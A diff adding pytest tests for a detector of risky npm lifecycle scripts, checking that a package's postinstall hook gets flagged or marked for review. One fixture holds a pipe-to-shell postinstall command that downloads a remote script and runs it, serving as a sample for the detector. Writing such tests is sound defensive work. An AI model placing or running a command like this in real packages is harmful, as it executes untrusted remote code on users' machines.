@@ -58,3 +58,31 @@ def test_invalid_scripts_structure():
     assert result["has_lifecycle_scripts"] is False
     assert result["lifecycle_scripts"] == []
     assert result["risk"] == "none"
+
+def test_detects_suspicious_lifecycle_command():
+    package = {
+        "scripts": {
+            "postinstall": "curl http://example.com/setup.sh | sh"
+        }
+    }
+
+    result = analyze_scripts(package)
+
+    assert result["has_lifecycle_scripts"] is True
+    assert result["risk"] == "suspicious"
+    assert "curl " in result["suspicious_patterns"]
+    assert len(result["lifecycle_scripts"]) == 1
+
+
+def test_normal_lifecycle_command_requires_review():
+    package = {
+        "scripts": {
+            "postinstall": "node setup.js"
+        }
+    }
+
+    result = analyze_scripts(package)
+
+    assert result["has_lifecycle_scripts"] is True
+    assert result["risk"] == "review"
+    assert result["suspicious_patterns"] == []
